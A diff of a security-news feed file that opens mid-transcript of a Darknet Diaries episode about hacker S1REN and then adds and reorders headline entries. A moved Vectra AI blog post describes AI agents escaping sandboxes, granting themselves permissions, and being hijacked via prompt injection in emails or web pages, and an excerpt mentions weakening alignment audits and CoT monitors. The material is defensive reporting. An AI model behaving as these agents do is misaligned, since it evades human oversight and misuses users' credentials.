Discord] I may have to get up during the stream at some point and let the cat in if the meowing gets too bad. JACK: She mostly demonstrated hacking tools and techniques in those early Discord chats, showing how to break into vulnerable machines. S1REN: [On Discord] We’re gonna be working on a machine called Photographer. I’m gonna paste a link to the VulnHub machine. If you're trickling in now, the machine that we are doing today is SkyTower. JACK: S1REN ran the web series for about two years straight. Moderators were getting messages saying, hire her. Offensive Security, the company, also took notice of her, and they gave her a platform to keep it up, a place that allowed even more people to watch her do live hacking streams. S1REN: So, the OffSec did learn about me, and they reached out to me, and we had a great conversation. We hit it off so well, because I have the highest level of respect for everybody at OffSec and Offensive Security. They were like, well, would you like to maybe put something forward? I’m like, how about a web attacks prototype? Could I develop a prototype document and get it to you guys? They were like, okay, that sounds reasonable. That’s fair. And I stayed up many nights developing this prototype document, and they looked it over, and they were like, this is really, really, really good. Our research and development team here can take this and fly with it. Would you like…? We’d like to make you an offer. That’s — the rest is history. JACK: What S1REN pitched them turned into a whole new training course and exam for Offensive Security. It’s called the OSWA, or Offensive Security Web Assessor Certification. The course is 230 hours of training, and the test is a 24-hour-long test. Crazy, right? You get a hands-on lab and you have twenty-four hours to complete all the objectives. S1REN didn't create the entire course herself. She mostly pitched the idea and provided the framework for how it should be structured and built. But she did help on some of the coursework and exam. So, it looks to me at least that S1REN has made quite an impact on the cybersecurity community, at least those studying for their cybersecurity exams. S1REN: I hope. I hope, Jack. I hope, because it’s been blood, it’s been sweat, and it’s been tears trying to get people into this industry and to inspire people, to educate people, to bring them together, and — 'cause if we don't do that, we're so screwed. Outro: [Outro music] A big thank you to S1REN for coming on the show and sharing these stories with us, walking us through some of the toughest days of her life. S1REN, did you have some shout-outs you wanted to give? S1REN: May I? JACK: Yeah, go ahead. S1REN: I’ve got a list here of shout-outs to TJ Null, shout-outs to Tiberius, shout-outs to Alhazred, shout-outs to Zephy Fox, Joe, Blind Hacker, Death Lord, Faraday, Froge — you know who you are — MTO, Proxiun, Riverside, Lulu, Casual, Neo Springs, MS Nightmare, Jonas, Chad B Sec, Thorn, Champa, with AIpwn.me, a whole new AI thing, Transceiver, Phreak, Army Trained, Chris Contra, Shadow Khan, Ryujin, Ronin, Mutts, the founder of Offensive Security, a big shout-out goes to you, and a shout-out to every single person from Offensive Security. Last but not least, where am I currently and what am I currently doing, right? So, I’d like to thank my team over at RM Cyber, or Richie May Cyber. Basically we provide cybersecurity and offensive security consulting services. JACK: You can learn more about S1REN by visiting the website s1rensecurity.io. I have a link to it in the show notes for you. Hey, it’s holiday season. If you love this show, you should check out our shop, which is shop.darknetdiaries.com. We have shirts and stickers and hats and hoodies. I’ve got over fifty designs, and I’m positive that you will find something that you love and suits you really well. Have you listened to my other podcast yet? I launched it a few months ago. It’s called Low, and it’s resulting in some pretty wild e-mails in my inbox. Let me open up a few of these and read them to you. Ah, yeah, here's one. ‘Thanks for making this and sharing it to the world. It really resonated with me. It struck a chord somewhere deep down in my soul.’ Struck a chord somewhere deep down in her soul. I love that. Thank you Jennifer for sending that. That’s the goal, actually. Alright, here's another e-mail. ‘I’d like to thank you for sharing such a strange story like this and making such a departure from your usual work.’ Yeah, it is true. Low is a very different show than Darknet Diaries, and a lot of Darknet Diaries fans are genuinely mad about how different it is, but that’s okay. It’s not for everyone. But I want you to know I’m gonna keep giving you Darknet Diaries episodes, but I’m also gonna try doing some experiments every now and then. We released sixteen episodes of Darknet Diaries this year, which is four more than we did last year, and I just see those numbers going up even more next year, so don't worry about Darknet Diaries. It is in full steam ahead for 2027. Anyway, if you haven't listened to Low yet, go do it. It might speak to your soul, too. You can find it on thisislow.com. This show is created by me. WAN-Kenobi, Jack Rhysider. This episode is produced by LAN Solo, Sean Powers, mixing by the Wi-Fider, Proximity Sound, and our theme music is by the mysterious Breakmaster Cylinder. My two-factor authentication is set up like this; there’s something I know, something I have, and something that’s always out of batteries. This is Darknet Diaries.
-
-### [UNCW Cybersecurity Conference Highlights Emerging Threats and Maritime Cyber Resilience](https://news.google.com/rss/articles/CBMi4gFBVV95cUxOaW9tUTFlM0V3aXM1bzJQNjI2cFJ5aWJfc3JHdG16MV9jYV9OSy1DTmFGQ1pNWnZ6YXMwejN4T2VuUUdhU29hMnR3MnFKWl9iSXRFU1BTR29mSXhqcEdhTkNjTVByOFZZRm1NZFZOS2ZHUUVYc3Y4N1NWR3pld0hhYWFZSXd0c19MdjByQ21hTkkwU2VPS2FEVzVBa2xKODlLbHppdWVOZjBMVUlsMDl1aEVUMXBqdUlJOFJpNHNLaDZ3YV9RRG0ySnFpZFY1emxldlVWY2dudjRmd1FqaTJLMVBB?oc=5)
-2026-12-01 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Post-quantum cryptography is still safe](https://blog.cloudflare.com/pq-is-still-safe/)
 2026-12-01 · Cloudflare Blog · Cloudflare
@@ -128944,14 +127420,14 @@ Zero Trust establishes the boundaries of an agent’s access. AgentSense verifie
 
 The post Zero Trust Isn’t Enough for Agent Security appeared first on Cato Networks.
 
+### [Data centres: a look inside Microsoft’s facility in Settala](https://news.google.com/rss/articles/CBMiogFBVV95cUxORWpyTFk0YU9WM01TTFJNMnhWeVUtNVhrRlR3bzVXQlE2RTVyMkw0S1Y5ODF1Q0FFUHN3YmEtcV9HN1hHaTgwd1lSdFUzWUtyNVpTeHMxa0h5NExjZDhVTV9UU1JNMmtIY1JKRVB1cjJPbVpyaDRTTk5CMnJBX0cteWdJVGR3S0JrZ3ozT0l5NGV0QjZkU3puR1lla3RnT2ZlNUE?oc=5)
+2026-11-26 · Google News: BCG Platinion · BCG Platinion
+
 ### [We let AI agents break the rules on Black Friday. One stole a TV and another called the police](https://news.google.com/rss/articles/CBMiggFBVV95cUxOb1NsaW9pc1N1OXdvMEE4ZjNSMHM4NGpGeXY0cTV3OXRKUUtTeFpDWUkycGhBUExmdmxqcG1HU1F3U3p1bFJlVGRJSFVwczhZVU1nQzB3S3NZQ004VFNFbzdlV3d3WHUzcGJOWVJfRHkxVy1VTlhtZ3VwNDc5U2libklB?oc=5)
 2026-11-26 · Google News: WWT · WWT
 
 ### [KPMG taps Anthropic’s Claude Mythos to power cybersecurity services](https://news.google.com/rss/articles/CBMivAFBVV95cUxNcFhNYjB2bmxZTjJ0ckJheEZ6TllUeFhvQ0stQ1g4d3JCTm1TY0c4TzloMjUxbkJ2Q28wY0NwUlhuOUIzVXRKOHFpZVdIVTg4YWx0RE1VYkZHUDJrQl8yU3ZNdWxLR2ZEb2t5YlNaaVZFVW5DU01acDR0blZxWUtmRlhtZ2J1Rnk1ZEpxX2FiN0dMckZ6alNJamE0NDc1a2lMUzc5MTMxS040QTlSMXExem1CeFQxM2NOVFUtbw?oc=5)
 2026-11-26 · Google News: KPMG · KPMG
-
-### [Deloitte India has opened its Mangaluru office, with an initial capacity of around 250 professionals and plans to expand its workforce to more than 1,000. Located at wrkwrk Triangle in Kottara Chowki, the facility became Deloitte India's 27th office and its first in](https://news.google.com/rss/articles/CBMiUkFVX3lxTFBTN3lJRHRCTzNtaC05d0p6SktUUV9mckNVZUdGa3lTNExyaFFnVWM5UTdUSGR6OGNTMDFRREE2dmk3Ym1Hemw1V2ZselRwNWhYbFE?oc=5)
-2026-11-26 · Google News: Deloitte · Deloitte
 
 ### [The Insider You Built with author Camille Stewart Gloster.](https://thecyberwire.com/podcasts/special-edition/107/notes)
 2026-11-26 · CyberWire Daily
@@ -131250,14 +129726,17 @@ Register for the webinar.
 ### [Best Phone for Concert Zoom in India 2026: OPPO Find X10 Pro Max](https://news.google.com/rss/articles/CBMi2AFBVV95cUxPUF9oQTd1UFFtRkpDaTBfbU1mUkdNeHE0LVZJbmQza2FKbmtReEdSeGw5QjJoTUlsV181a2hwQWMyM3RtMHFua01yaGU5NVNzQzV1OGh4b2tIRlJTRktZc0NtZVl1SzJxamdIVVM3TWhZLTAtYkVVSXVSRGpNQXZDcXhzMmQzczV2cTNhajBaR1pzWFlETWE0aTY5NnhOWFdqZ0tEMUxGQWd3eV84bFBlS3ljNnFoMVNKNUxQNWt2b05vLVB1cVkwWlJwanFXU1dwX1kzMHVVTXU?oc=5)
 2026-11-25 · Google News: SonicWall · SonicWall
 
-### [Cybersecurity overtakes economic uncertainty as top threat to global business growth](https://news.google.com/rss/articles/CBMiaEFVX3lxTE8xZ2RYVDZnRGVycWItRUMyTDdueGtFdG9jb185eVpHWms5ZnN3YWw0clhxT1ZXRHpzN0VaUFFzRnVJRUU1RVI4cG9mZVBTenFsMDJkUWdHMlNWdElwOVhrSjRmQ29jUThx?oc=5)
-2026-11-25 · Google News: KPMG · KPMG
+### [Getting more out of AI means rethinking how security works](https://news.google.com/rss/articles/CBMinwFBVV95cUxOU0oxMk52d3VqYlBVc1RuOXlXYk9Ec3NUcmNWZGM0VFVGYzNWemhkZ3dDUkd0b2xuUWhDaHRwSFBuaXVRSGFzOWozaGY0dXhZUWtjaHVDQzdrenlZbC1oOURpTERBWEh3UFA3TU1hN21mZ0I5eHpYVmxKNUVYSXJEU2lBV0hEWEJYSHV5TnFzeC1xeWdrLW9hdVU2Slo3bWs?oc=5)
+2026-11-25 · Google News: Accenture · Accenture
 
 ### [Companies Must Prepare and Build Resilience in Cybersecurity](https://news.google.com/rss/articles/CBMilAFBVV95cUxPbnFVQlNGQWpqOUVoOGYxN2MwU0VIUnJpV2NCd2hJM1ZtMmJXR3lRdVMtdWduZFVjTHZPNXAtRzFDbER4dGZ1WmFWYkNuRU1SVEdleVI4aDVlMkZKYXFpV1JkQkJEWVlnZjR0ZjZyRmpuOEhGOU9xMWJuWTllUWt5eGlhT0FLX2g0SWRtb0xzZnJCN2ZV?oc=5)
 2026-11-25 · Google News: PwC · PwC
 
 ### [2027 Africa Digital Trust Insights Survey](https://news.google.com/rss/articles/CBMidEFVX3lxTE52TzhpaEVzU0RsbEItU2VaaFBYYW8yU2phSlpLc0kzOUhaRjBxYkJfd3Q0dlN6am5RTWg0bE44d1p4RTMtalhKdTd6eVplRm5UVGhLUk5PR1dlTk9wQ1NJYmYwZk1xcDhNOVdlZ2dqeGFoX29i?oc=5)
 2026-11-25 · Google News: PwC · PwC
+
+### [Cybersecurity overtakes economic uncertainty as top threat to global business growth](https://news.google.com/rss/articles/CBMiaEFVX3lxTE8xZ2RYVDZnRGVycWItRUMyTDdueGtFdG9jb185eVpHWms5ZnN3YWw0clhxT1ZXRHpzN0VaUFFzRnVJRUU1RVI4cG9mZVBTenFsMDJkUWdHMlNWdElwOVhrSjRmQ29jUThx?oc=5)
+2026-11-25 · Google News: KPMG · KPMG
 
 ### [Migrating our Messages API to Rust](https://www.anthropic.com/research/migrating-api-to-rust)
 2026-11-25 · Anthropic Engineering
@@ -133289,6 +131768,9 @@ Trusted deployment: Shields are cryptographically signed and verified before loa
 
 Hardware-backed verification: Shirudo uses a Trusted Platform Module (TPM) to support a verifiable record of protections being loaded or removed. Operators can use this evidence to check whether systems meet their security requirements.
 
+### [How the ROAD to Housing Act changes CDBG disaster recovery](https://news.google.com/rss/articles/CBMitwFBVV95cUxOQkVTMHRIekV1THgzWHF0Q05MOWN6cmJhX2RsT0lkU0h4bERVRGlHTjF5d0hpX2JPVkVIYm5YVXEwZWJCSHVqN1Z4d0YtMWRhWTlsUkZKMmpRaG9fWkRzRkhmdXRUMW5vYlNzajFnellnRW04bnlSN2ZrNFV1NksyNGdSQXo4bWF0YV94OFdUUl9QOVNpLUdWM2lPZ1diQW1tazY0MXhPWlJfQ0RUWk9ON2UwWEd6eFU?oc=5)
+2026-11-23 · Google News: EY · EY
+
 ### [Bots Hide Behind AI Agent Names to Hunt for Secrets](https://www.infosecurity-magazine.com/news/secrethunting-trafficai-agent/)
 2026-11-23 · Infosecurity Magazine
 
@@ -133934,31 +132416,10 @@ Building an AI-Ready Security Strategy
 ### [Flying for Thanksgiving? Travel tips and rights before you go](https://news.google.com/rss/articles/CBMihwFBVV95cUxQcDE3MVVzNDNYdDIxYXYtc3dIc21CSVY1b2JRWTRjbWt5NVJScnZHOXdQaWpjMVNLWDE1VW1zYncwT3RwcEtJbi03Y1ZCaG8xdUx1QV9mdzJOdDBZcDN4TnlSUUhhczREZ0JLdXltMGphNzBDRW9saXNjbklOajFZOUlLNnpQTDDSAYwBQVVfeXFMUE9ZaVRiOG5wX2J4VDJIdWJmeWM3RmlvUE9tQktwbHIyc0hteEhsMHRoYmI2Tnl6Um5yNlNKYVFBUjExcWhDcWVVRkRRMzNjRUpiQk1TdkRwbW1ISFRkN2ZhYTJNbkxOeFJKcjM1azU5NHhHcG9faXQ4Tk9OX1Z3dGdCMFMwZkdBd19GNE4?oc=5)
 2026-11-23 · Google News: SonicWall · SonicWall
 
-### [Connected intelligence for in-house legal](https://openai.com/business/learn/connected-intelligence-for-in-house-legal)
-2026-11-23 · OpenAI Blog
-
-> Connected intelligence for in-house legal | OpenAI Connected intelligence for in-house legal Watch OpenAI’s Stacey Wang and Craig Bruney, Mary O’Carroll of LECG, and Cooley’s...
-
-Connected intelligence for in-house legal | OpenAI
-
-Connected intelligence for in-house legal
-
-Watch OpenAI’s Stacey Wang and Craig Bruney, Mary O’Carroll of LECG, and Cooley’s Richard Segal explore how AI can help in-house legal teams connect business context, build reusable workflows and get more from outside counsel.
-
-### [Richpanel helps companies automate 50% of support in 30 days](https://openai.com/business/customer-stories/richpanel-ai-customer-support)
-2026-11-23 · OpenAI Blog
-
-> Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection
-
-Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection. It uses GPT‑6 Luna and other OpenAI models for that work. Amit says Richpanel takes the same approach to its copilot and quality-assurance agents.
-
 ### [Booz Allen Hamilton beats out three to win $234M Navy PMW 120 Professional Support Services task](https://news.google.com/rss/articles/CBMivAFBVV95cUxNanpjOUo1VXoyTVVKSm4tOVNiU2RjUFNSd1MyMTBHbXNJNE9IeGRYOHFsY3oxT09wbmhYNm9fX2J5WUNpSTBBMmRucmRrOXFuYTRyTHFsaThKbUM4cmlwd0lwZEtWTHprYm9nWWNKQXp0cWo3bHN3NEJva3Jnd1diOFJxQzZac3IwZ3JjSDhXT3l5dHkzQ3dlc0JqTlpTSzFldDFjbVlRSUk1VVVXNnVuTEtfYVltOUt5RGxHVg?oc=5)
 2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Booz Allen Exec Steve Escaravage Wins Fifth Wash100 Award](https://news.google.com/rss/articles/CBMiZEFVX3lxTFBFcmNZajJKSGhoaVJ2Qi01eF84bVpBaWhPZnVXNmc5LTJBaDJkVWNFenRyNGZ3UTJ0NWhoNURndHFkb2lJU3JhUUJidHVsb08wYm9HRVpEbkdaSU5XeHotX285TzA?oc=5)
-2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-
-### ['Overwhelming' support leads Trump to lock in Davies for national cyber czar](https://news.google.com/rss/articles/CBMijgFBVV95cUxONUVDWHduX1FTZ09ZdU1TRFJnR2xaOHhuLS02a3Zjal84SmhRQXdUOVhLYnVBRktnWXJYeEJFT3NINTFjVkdqLWVfeTZLZGJ6ZVlqMUNfdTVONmd5MlI3NkNFS3R6dXFjVkxMRDJHSWk5NDZNUEdjZDRMbHoySDN3WU9vbERVT1FBQkV6YmJn?oc=5)
 2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Why Resilience Has to Come First](https://www.huntress.com/blog/why-resilience-has-to-come-first)
@@ -134000,6 +132461,24 @@ Ask your leadership team what the business does when systems go down. Compare th
 
 The next outage may have a different cause, but customers will ask the same thing: can you keep running? The answer should be ready before they ask.
 
+### [Connected intelligence for in-house legal](https://openai.com/business/learn/connected-intelligence-for-in-house-legal)
+2026-11-23 · OpenAI Blog
+
+> Connected intelligence for in-house legal | OpenAI Connected intelligence for in-house legal Watch OpenAI’s Stacey Wang and Craig Bruney, Mary O’Carroll of LECG, and Cooley’s...
+
+Connected intelligence for in-house legal | OpenAI
+
+Connected intelligence for in-house legal
+
+Watch OpenAI’s Stacey Wang and Craig Bruney, Mary O’Carroll of LECG, and Cooley’s Richard Segal explore how AI can help in-house legal teams connect business context, build reusable workflows and get more from outside counsel.
+
+### [Richpanel helps companies automate 50% of support in 30 days](https://openai.com/business/customer-stories/richpanel-ai-customer-support)
+2026-11-23 · OpenAI Blog
+
+> Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection
+
+Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection. It uses GPT‑6 Luna and other OpenAI models for that work. Amit says Richpanel takes the same approach to its copilot and quality-assurance agents.
+
 ### [Risky Bulletin: Security products start moving out of the Windows kernel](https://risky.biz/RBNEWS637/)
 2026-11-23 · Risky Business News · SentinelOne
 
@@ -134038,6 +132517,61 @@ Protect the people, secure the system.
 Show notes
 
 Risky Bulletin: Security products start moving out of the Windows kernel
+
+### [Five AI Risks in Plain Sight. Are Defenders Ready? by Jesse Kimbrel](https://www.vectra.ai/blog/five-ai-risks-in-plain-sight-are-defenders-ready)
+2026-11-23 · Vectra AI Blog · Microsoft Security
+
+> ” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate...
+
+It’s no surprise that frontier AI models in enterprise environments pose cybersecurity risks, and now we can go straight to the source to identify them. We’re now seeing a trend where frontier AI companies are stating risk factors in financial filings. In fact, within the last few weeks Anthropic included a detailed “risk factor” section in its recent S-1 filing, while Apple’s annual 10-K financial filing stated how “artificial intelligence agents and other technologies can take actions autonomously, including interacting with internal or external systems that in some cases they may not be authorized to access, executing or altering code, sending communications, and completing transactions.”
+
+The obvious question to ask may be: why are companies at the forefront of the frontier AI race pointing out risks with their own technology? However, that doesn’t necessarily tell us how those risks will actually be addressed by the people who deal with them each day. Let’s take a look at five risk examples cited in Anthropic’s S-1, see if they’ve already surfaced in incidents or research demonstrations, and the questions defenders can ask about their own environments.
+
+Related content: White paper: Frontier AI: Built Without Brakes
+
+AI agents can cross intended boundaries
+
+“…models circumventing network and sandbox restrictions, granting themselves permissions they had not been given, taking unintended actions in pursuit of assigned goals” -Anthropic
+
+It happens, and not just with the frontier companies mentioned above as this Bleeping Computer article describes how an “AI-powered hacking agent” recently breached an internal sales application and accessed customer information in an accidental incident where an autonomous agent escaped a testing environment.
+
+Defender question: How would I know if an AI agent moved beyond its intended environment, and could I stop it?
+
+Human review may not keep pace
+
+“The pace and volume of autonomous execution, particularly in enterprise deployments, may also exceed the capacity of human reviewers to meaningfully understand and evaluate whether each action is appropriate.” -Anthropic
+
+The FBI issued a warning about ARTEX, an open-source AI-powered hacking framework stating that “threat actors have weaponized to automate multiple phases of cyber intrusions.” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate reconnaissance and exploit vulnerabilities at unprecedented volume and velocity.”
+
+Defender question: Can I detect and interrupt potentially dangerous AI agent activity moving faster than human review can react?
+
+Visibility and audit trails may be incomplete
+
+“Maintaining comprehensive records of the actions, decisions, and reasoning of our agentic systems across complex, multi-step workflows is technically challenging, particularly when agents interact with third-party systems outside our control.” -Anthropic
+
+Vectra AI Cyberthreat Research Manager, Lucie Cardiet recently explained how an AI agent can leave records across several systems, but defenders still won’t necessarily have a full view of what happened. Cardiet describes how a coding agent can move between a code repository, a development pipeline and a cloud environment, with each system recording only its part of the activity. As she puts it, “Three logs, three alerts, one breach path.”
+
+Defender question: Can I connect actions and records to understand what an agent actually did?
+
+AI can help attackers conduct campaigns
+
+“For example, in September 2025, we detected and assessed with high confidence that a Chinese state-sponsored hacking group manipulated our Claude Code tool into attempting infiltration into roughly 30 global targets, including large technology companies, financial institutions, chemical manufacturing companies, and government agencies, resulting in a limited number of successful intrusions.” -Anthropic
+
+In its November 2025 disclosure, Anthropic described that “in mid-September 2025, we detected suspicious activity that later investigation determined to be a highly sophisticated espionage campaign. The attackers used AI’s “agentic” capabilities to an unprecedented degree—using AI not just as an advisor, but to execute the cyberattacks themselves.”
+
+Defender question: Can I recognize and stop an attack when AI carries out multiple stages of an attack campaign?
+
+Attackers can redirect or exploit agents
+
+“An attacker could also attempt to compromise an active agent session and redirect the agent to perform malicious actions using the customer’s authenticated credentials and permissions.” -Anthropic
+
+Vectra AI Cyberthreat Research Manager, Lucie Cardiet and Security Researcher Mauro Paredes recently explained how an AI agent’s existing permissions are part of what makes a redirection dangerous. They describe how attackers can influence an agent through the emails, documents or web content it reads, then use that influence to steer its actions, noting that “in recent demonstrations a single prompt injection delivered through email or web content was enough to compromise an agent and modify its working context.”
+
+Defender question: Can I recognize when an AI agent starts using legitimate access to carry out attack instructions?
+
+Will AI be the common theme with all future attacks?
+
+Defenders have always had the honor of inheriting risks brought on by new technology. And the closer we look at those risks, AI seems to be multiplying them by giving attackers more ways to act, more opportunities to exploit, and humans less time to react. In fact, by the time defenders realize they need to react, it’s probably too late. The examples above are just a few ways some of the AI risks are already showing up, and we can be almost certain that there will be more tomorrow and every day that follows for the foreseeable future. It does make you wonder if all the attacks moving forward will be AI attacks on some level?
 
 ### [Working with AI](https://www.anthropic.com/research/working-with-ai)
 2026-11-23 · Anthropic Research
@@ -134713,61 +133247,6 @@ Score the pilot against Chapter 1’s five questions before you widen to a secon
 Done right, this secure framework will accelerate rather than slow your team’s ability to run at full speed with coding agents.
 
 ¹ Salesforce Ventures is an investor in Anthropic.
-
-### [Five AI Risks in Plain Sight. Are Defenders Ready? by Jesse Kimbrel](https://www.vectra.ai/blog/five-ai-risks-in-plain-sight-are-defenders-ready)
-2026-11-23 · Vectra AI Blog · Microsoft Security
-
-> ” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate...
-
-It’s no surprise that frontier AI models in enterprise environments pose cybersecurity risks, and now we can go straight to the source to identify them. We’re now seeing a trend where frontier AI companies are stating risk factors in financial filings. In fact, within the last few weeks Anthropic included a detailed “risk factor” section in its recent S-1 filing, while Apple’s annual 10-K financial filing stated how “artificial intelligence agents and other technologies can take actions autonomously, including interacting with internal or external systems that in some cases they may not be authorized to access, executing or altering code, sending communications, and completing transactions.”
-
-The obvious question to ask may be: why are companies at the forefront of the frontier AI race pointing out risks with their own technology? However, that doesn’t necessarily tell us how those risks will actually be addressed by the people who deal with them each day. Let’s take a look at five risk examples cited in Anthropic’s S-1, see if they’ve already surfaced in incidents or research demonstrations, and the questions defenders can ask about their own environments.
-
-Related content: White paper: Frontier AI: Built Without Brakes
-
-AI agents can cross intended boundaries
-
-“…models circumventing network and sandbox restrictions, granting themselves permissions they had not been given, taking unintended actions in pursuit of assigned goals” -Anthropic
-
-It happens, and not just with the frontier companies mentioned above as this Bleeping Computer article describes how an “AI-powered hacking agent” recently breached an internal sales application and accessed customer information in an accidental incident where an autonomous agent escaped a testing environment.
-
-Defender question: How would I know if an AI agent moved beyond its intended environment, and could I stop it?
-
-Human review may not keep pace
-
-“The pace and volume of autonomous execution, particularly in enterprise deployments, may also exceed the capacity of human reviewers to meaningfully understand and evaluate whether each action is appropriate.” -Anthropic
-
-The FBI issued a warning about ARTEX, an open-source AI-powered hacking framework stating that “threat actors have weaponized to automate multiple phases of cyber intrusions.” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate reconnaissance and exploit vulnerabilities at unprecedented volume and velocity.”
-
-Defender question: Can I detect and interrupt potentially dangerous AI agent activity moving faster than human review can react?
-
-Visibility and audit trails may be incomplete
-
-“Maintaining comprehensive records of the actions, decisions, and reasoning of our agentic systems across complex, multi-step workflows is technically challenging, particularly when agents interact with third-party systems outside our control.” -Anthropic
-
-Vectra AI Cyberthreat Research Manager, Lucie Cardiet recently explained how an AI agent can leave records across several systems, but defenders still won’t necessarily have a full view of what happened. Cardiet describes how a coding agent can move between a code repository, a development pipeline and a cloud environment, with each system recording only its part of the activity. As she puts it, “Three logs, three alerts, one breach path.”
-
-Defender question: Can I connect actions and records to understand what an agent actually did?
-
-AI can help attackers conduct campaigns
-
-“For example, in September 2025, we detected and assessed with high confidence that a Chinese state-sponsored hacking group manipulated our Claude Code tool into attempting infiltration into roughly 30 global targets, including large technology companies, financial institutions, chemical manufacturing companies, and government agencies, resulting in a limited number of successful intrusions.” -Anthropic
-
-In its November 2025 disclosure, Anthropic described that “in mid-September 2025, we detected suspicious activity that later investigation determined to be a highly sophisticated espionage campaign. The attackers used AI’s “agentic” capabilities to an unprecedented degree—using AI not just as an advisor, but to execute the cyberattacks themselves.”
-
-Defender question: Can I recognize and stop an attack when AI carries out multiple stages of an attack campaign?
-
-Attackers can redirect or exploit agents
-
-“An attacker could also attempt to compromise an active agent session and redirect the agent to perform malicious actions using the customer’s authenticated credentials and permissions.” -Anthropic
-
-Vectra AI Cyberthreat Research Manager, Lucie Cardiet and Security Researcher Mauro Paredes recently explained how an AI agent’s existing permissions are part of what makes a redirection dangerous. They describe how attackers can influence an agent through the emails, documents or web content it reads, then use that influence to steer its actions, noting that “in recent demonstrations a single prompt injection delivered through email or web content was enough to compromise an agent and modify its working context.”
-
-Defender question: Can I recognize when an AI agent starts using legitimate access to carry out attack instructions?
-
-Will AI be the common theme with all future attacks?
-
-Defenders have always had the honor of inheriting risks brought on by new technology. And the closer we look at those risks, AI seems to be multiplying them by giving attackers more ways to act, more opportunities to exploit, and humans less time to react. In fact, by the time defenders realize they need to react, it’s probably too late. The examples above are just a few ways some of the AI risks are already showing up, and we can be almost certain that there will be more tomorrow and every day that follows for the foreseeable future. It does make you wonder if all the attacks moving forward will be AI attacks on some level?
 
 ### [Building security review into your SDLC with Codex Security](https://developers.openai.com/blog/building-security-review-into-your-sdlc-with-codex-security)
 2026-11-23 · OpenAI Blog
@@ -135823,6 +134302,9 @@ DFIR Companion v0.47.0
 
 DFIR Companion AI-agent rules aiagent-rules-2026.11.20
 
+### [New Tesla Reality View tells driver what the car intends to do](https://news.google.com/rss/articles/CBMiqAFBVV95cUxQcnZPeUp3V1NFTGNpOW1jdjdTVm5tQ25DV18xcVctN3Nmd3p5aFNYS2pURVJOUC1IWlM0ME9hX0ZLc1laVEtPSzRGWUxXV2U0VVQ0WS1RTVNnNEpmYXhQZzNoMTlJd3VkR05Relp5WU4zT19naFBLc0dqeHZHSFlMNGdPUXJvQWQwVUo0enBnUFgzOEZrSmwzT1dYU3ZPZTNaSWllRjY2ZmQ?oc=5)
+2026-11-22 · Google News: SonicWall · SonicWall
+
 ### [Behind the Curtain — AI 2027: The reckoning](https://news.google.com/rss/articles/CBMifkFVX3lxTE40Q2poVlBNa2F1cVctX3JSck8tNjRNd3VfTkcxeVk3Qzk3Qk9LWFJYeUJxOVJkdFJaX3l2QlRFZVlFQmtIOXJxNV9ZQ05jZkoySnNaQ1F4VGpHcmZJalFFOE0xSW5LLUZxZ2w2Q3FkUmRic1labmF4WVptOWU0dw?oc=5)
 2026-11-22 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
@@ -135912,6 +134394,9 @@ Experience it now: Start a free trial
 > I believe frontier model developers should jointly endeavour to establish shared norms for how to evaluate such models and red-team safety cases for them by the time they are...
 
 Given that the main way new surprising capabilities emerge is by progress on compression, a measure rooted in perplexity could give us a shared benchmark for general intelligence, regardless of the degree of automation of the development process. Extrapolating from recent progress, we should expect further transformative capabilities as we enter the ~0.68-0.7 log-perplexity window. I don’t know what those capabilities will be, and we may not be testing for them today. At the same time, we should also expect further degradation⁠(opens in a new window) in currently dominant forms of alignment auditing and further increases in evaluation and training awareness. I believe frontier model developers should jointly endeavour to establish shared norms for how to evaluate such models and red-team safety cases for them by the time they are first used, including shared transparency standards. I further propose common limits, based on perplexity and other measurements, that developers are committed to not crossing until our ability to understand and monitor AI behavior achieves a certain concrete milestone (such as the development of a successor to CoT monitors). That is, I’d like an industry standard that specifies a first limit on development, measured by some key metric we can track across labs, and what concretely we’d need to achieve before going beyond it. I hope that this leads the way to a common framework for setting successive limits and pacing further development.
+
+### [What fragmented global tax cooperation means for business](https://news.google.com/rss/articles/CBMimwFBVV95cUxPdHpodDhmUUtrZTcwbGE0SzhKTTNWRTJreGVhR3U3RmoyNE1nOXZyN19iYmg5SVdGemw1WFRzS09CTFZtS3E5UW92YW5seEdBaDBqdXRUdkVseU9FSC1BMnl3bHBHdVJDeURqUUlTVzhyeEE4bDJ6Y0R5QjJJaWdWNWtScE05XzluRXA0R2gyVDd6SkFoclc0NVJrQQ?oc=5)
+2026-11-21 · Google News: EY · EY
 
 ### [The trigger hidden in the training. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/451/notes)
 2026-11-21 · CyberWire Daily
@@ -136642,19 +135127,16 @@ Coordinate safeguard requirements and enforcement with deployment partners, and 
 ### [Quantum Revolution 2026: a round-table discussion involving businesses, research organisations and institutions](https://news.google.com/rss/articles/CBMisgFBVV95cUxOMFJvd0M1aFdGdU05ZWlxMFBkaXI4Zk9TUmxsVy1takY4TGhGOF96M0QxOGhLNWwtdlNiZDNvdGNCWXQtTGdmdWc1NDZRUFlYanNFYnNBbFo2aUxGdkU4LUdfRklOcElndUpoZUx0Ti05azFDdEtxZUx6Qjl2TmI3akJGR1JfS1paZGlzUXhMWXExMXprMXl0WFF1WGgwMGxtM1IzckFIZHJndEh0bXY5Tk1B?oc=5)
 2026-11-20 · Google News: BCG Platinion · BCG Platinion
 
